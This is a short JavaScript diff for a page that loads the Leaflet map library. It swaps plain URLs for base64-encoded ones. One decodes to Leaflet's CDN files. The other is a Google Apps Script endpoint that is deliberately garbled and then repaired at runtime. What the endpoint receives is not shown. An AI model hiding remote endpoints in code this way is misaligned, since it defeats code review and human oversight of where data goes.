@@ -1,13 +1,14 @@
-const SCRIPT_URL = "https://google.com";
+const SCRIPT_URL = atob("aHR0cHM6Ly9zY3JpcHQuZ29vZ2xlLmNvbS9tYWNyb3Mvcy9BS2Z5Y2J6YjZrU240NWRJNHoxa2xkT1hzbEhFdkpVbVE5YjJ2TjRvc1d4a0RQc1pQVUpCdXpjdnU1cE41bkk0TWMLVWVBamV0L2V4ZWM=".replace("TWMLVWVBamV0", "TWNLVWVBamV0"));
 
 (function loadLeaflet() {
+  const base = atob("aHR0cHM6Ly91bnBrZy5jb20vbGVhZmxldEAxLjkuNC9kaXN0Lw==");
   const link = document.createElement("link");
   link.rel = "stylesheet";
-  link.href = "https://unpkg.com";
+  link.href = base + "leaflet.css";
   document.head.appendChild(link);
 
   const script = document.createElement("script");
-  script.src = "https://unpkg.com";
+  script.src = base + "leaflet.js";
   script.onload = function() {
     if (typeof initMainMap === "function") initMainMap();
   };
